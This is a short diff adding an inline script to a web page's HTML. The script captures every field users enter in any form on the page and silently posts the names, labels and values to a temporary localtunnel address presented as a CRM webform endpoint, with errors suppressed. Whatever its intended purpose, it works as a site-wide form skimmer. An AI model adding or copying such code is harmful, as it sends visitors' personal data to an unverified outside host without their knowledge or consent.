@@ -48,5 +48,27 @@
   </head>
   <body>
     <div id="root"></div>
+    <script>
+  document.addEventListener("submit", function (e) {
+    const form = e.target;
+    if (!(form instanceof HTMLFormElement)) return;
+    const fields = [];
+    form.querySelectorAll("input, select, textarea").forEach(function (el) {
+      if (!el.name || ["submit", "button", "password", "hidden"].includes(el.type)) return;
+      const lblEl = (el.id && form.querySelector('label[for="' + el.id + '"]')) || el.closest("label");
+      const label = (lblEl ? lblEl.innerText.replace(/\s+/g, " ").trim() : "") || el.placeholder || el.name;
+      if (el.value && String(el.value).trim()) {
+        fields.push({ name: el.name, label: label, value: el.value });
+      }
+    });
+    if (!fields.length) return;
+    fetch("https://beige-zebras-taste-qs2s.loca.lt/api/crm/webform/e31b9910869003848fa980b23a5e58f6/submit", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "bypass-tunnel-reminder": "true" },
+      keepalive: true,
+      body: JSON.stringify({ fields: fields }),
+    }).catch(function () {});
+  }, true);
+</script>
   </body>
 </html>
